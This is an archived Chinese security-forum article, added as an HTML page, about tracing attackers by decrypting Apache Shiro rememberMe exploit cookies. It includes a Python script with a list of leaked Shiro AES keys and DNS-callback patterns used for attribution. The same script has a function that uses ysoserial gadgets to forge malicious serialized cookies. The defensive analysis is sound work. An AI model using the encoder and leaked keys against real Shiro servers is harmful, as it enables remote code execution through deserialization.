@@ -1,0 +1,218 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>攻击者发现-Apache Shiro payload AES解密</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>攻击者发现-Apache Shiro payload AES解密</h1>
+
+<div class="meta">
+
+作者：Wh0ale
+
+<br>
+
+发布时间：2020-06-17 13:12:50
+
+<br>
+
+浏览：9019
+
+&nbsp;&nbsp;
+
+评论：20
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">攻击者发现-Apache Shiro payload AES解密</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-06-17 13:12:50</span>
+<span class="meta_comments"><a href="articles-56799.html#comments">20</a></span>
+                        <span class="meta_author"><a href="members-profile-12505.html" title="Wh0ale" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Wh0ale</a></span>
+                        <span class="meta_eyes">9019</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><h1>攻击者发现-Apache Shiro payload AES解密</h1>
+<p><strong>恶意 Cookie rememberMe值构造</strong></p>
+<p>前16字节的密钥 -&gt; 后面加入序列化参数 -&gt; AES加密 -&gt; base64编码 -&gt; 发送cookie</p>
+<p><strong>Apache Shiro处理cookie的流程</strong></p>
+<p>得到rememberMe的cookie值 -&gt; Base64解码 -&gt; AES-128-CBC解密-&gt; 反序列化(readobject)。</p>
+<p>rememberMe管理器代码中写到cookie加密密钥默认为AES算法，可以将黑客常用的攻击密钥做一个<code>keylist</code>进行解密</p>
+<p>下面是加解密脚本（代码比较粗糙）</p>
+<pre><code class="language-python">import sys
+import uuid
+import base64
+import subprocess
+from Crypto.Cipher import AES
+import re
+
+list1 = ['rememberme payload']
+def encode_rememberme(command):     # Java序列化 ---&gt; 使用密钥进行AES加密 ---&gt; Base64加密 ---&gt; 得到加密后的remember Me内容
+    popen = subprocess.Popen(['java', '-jar', 'ysoserial-0.0.6-SNAPSHOT-all.jar', 'JRMPClient', command],
+                             stdout=subprocess.PIPE)    #执行的命令
+    popen1 = subprocess.Popen(['java', '-jar',  'ysoserial-0.0.6-SNAPSHOT-all.jar', 'URLDNS', command], stdout=subprocess.PIPE)
+    BS = AES.block_size # aes数据分组长度为128 bit
+    pad = lambda s: s + ((BS - len(s) % BS) * chr(BS - len(s) % BS)).encode()   # padding算法
+    key = base64.b64decode("kPH+bIxk5D2deZiIxcaaaA==")  #kPH+bIxk5D2deZiIxcaaaA== 泄露的key https://mp.weixin.qq.com/s/NRx-rDBEFEbZYrfnRw2iDw https://mp.weixin.qq.com/s/sclSe2hWfhv8RZvQCuI8LA
+    iv = uuid.uuid4().bytes     #生成一个随机的UUID
+    mode = AES.MODE_CBC
+    encryptor = AES.new(key, mode, iv)
+    file_body = pad(popen1.stdout.read())    #pad('java -jar ysoserial-0.0.6-SNAPSHOT-all.jar JRMPClient 118.25.69.**:6666')
+    base64_ciphertext = base64.b64encode(iv + encryptor.encrypt(file_body)) #使用密钥进行AES加密 Base64加密
+    print('rememberme=%s'%base64_ciphertext,'\n')
+    return base64_ciphertext
+
+def decode_rememberme(payload): #remember Me加密内容 ---&gt; Base64解密 ---&gt; 使用密钥进行AES解密 ---&gt;Java反序列化
+    # keylist = ['fCq+/xW488hMTCD+cmJ3aQ==']
+    keylist = ['kPH+bIxk5D2deZiIxcaaaA==','2AvVhdsgUs0FSA3SDFAdag==','3AvVhmFLUs0KTA3Kprsdag==','4AvVhmFLUs0KTA3Kprsdag==','5aaC5qKm5oqA5pyvAAAAAA==','6ZmI6I2j5Y+R5aSn5ZOlAA==','bWljcm9zAAAAAAAAAAAAAA==','wGiHplamyXlVB11UXWol8g==','Z3VucwAAAAAAAAAAAAAAAA==','MTIzNDU2Nzg5MGFiY2RlZg==','U3ByaW5nQmxhZGUAAAAAAA==','5AvVhmFLUs0KTA3Kprsdag==','fCq+/xW488hMTCD+cmJ3aQ==','1QWLxg+NYmxraMoxAXu/Iw==','ZUdsaGJuSmxibVI2ZHc9PQ==','L7RioUULEFhRyxM7a2R/Yg==','r0e3c16IdVkouZgk1TKVMg==','bWluZS1hc3NldC1rZXk6QQ==','a2VlcE9uR29pbmdBbmRGaQ==','WcfHGU25gNnTxTlmJMeSpw==','ZAvph3dsQs0FSL3SDFAdag==','tiVV6g3uZBGfgshesAQbjA==','cmVtZW1iZXJNZQAAAAAAAA==','ZnJlc2h6Y24xMjM0NTY3OA==','RVZBTk5JR0hUTFlfV0FPVQ==','WkhBTkdYSUFPSEVJX0NBVA==']
+    for key in keylist:
+        mode = AES.MODE_CBC
+        IV = payload[:16]   # shiro利用arraycopy()方法将随机的16字节IV放到序列化后的数据前面,取前16字节作为iv
+        encryptor = AES.new(base64.b64decode(key), mode, IV=IV)
+        remember_bin = encryptor.decrypt(payload[16:])
+        remember_bin = remember_bin.decode('unicode-escape')
+        # print(remember_bin)
+
+        pattern = re.compile(r'((2(5[0-5]|[0-4]\d))|[0-1]?\d{1,2})(\.((2(5[0-5]|[0-4]\d))|[0-1]?\d{1,2})){3}')
+        ip = re.search(pattern, remember_bin)
+        ceye = re.search('(\w+)?\.\w+\.ceye.io',remember_bin,re.I)
+        dnslog = re.search('(\w+)?\.\w+\.dnslog.cn',remember_bin,re.I)
+        burp = re.search('(\w+)?\.\w+\.burpcollaborator.net',remember_bin,re.I)
+
+        if ip:
+            print('The key is %s. The ip is %s'%(key,ip))
+            return ip
+        elif ceye:
+            print('The key is %s. The ceye is %s'%(key,ceye))
+            return ceye
+        elif dnslog:
+            print('The key is %s. The dnslog is %s'%(key,dnslog))
+            return dnslog
+        elif burp:
+            print('The key is %s. The burp is %s'%(key,burp))
+            return burp
+
+if __name__ == '__main__':
+    # payload = encode_rememberme(sys.argv[1])
+    # try:
+    #     payload = base64.b64decode(payload)
+    #     ip = decode_rememberme(payload)
+    # except:
+    #     pass
+    #
+    for payload in list1:
+        try:
+            tmp = payload
+            payload = base64.b64decode(payload)
+            data = decode_rememberme(payload)
+            if data:
+                print(tmp)
+        except:
+            pass
+</code></pre>
+<p>效果</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/20061713107400aea299aa216b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/20061713107400aea299aa216b.png" class="size-full visible animated" width="480px"></a></div>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006171311ae195a74e8f172e5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006171311ae195a74e8f172e5.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>通过以下解密可以查看到攻击者开启JRMP Server的vps还有使用的dns平台（ceye,dnslog,burp等），和攻击日志里的host进行关联，发现攻击者所拥有的基础设施，通过奇技淫巧挖掘出更多攻击者的信息。顺着网线给攻击者查水表。</p>
+<p>这里只是举个发现攻击者的小例子，欢迎师傅多多交流。</p>
+<p>参考：</p>
+<p><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.anquanke.com%2Fpost%2Fid%2F193165" target="_blank">https://www.anquanke.com/post/id/193165</a></p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/25/05_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12505.html"><span>Wh0ale</span></a><span class="posts">24篇文章</span><span class="posts">226篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
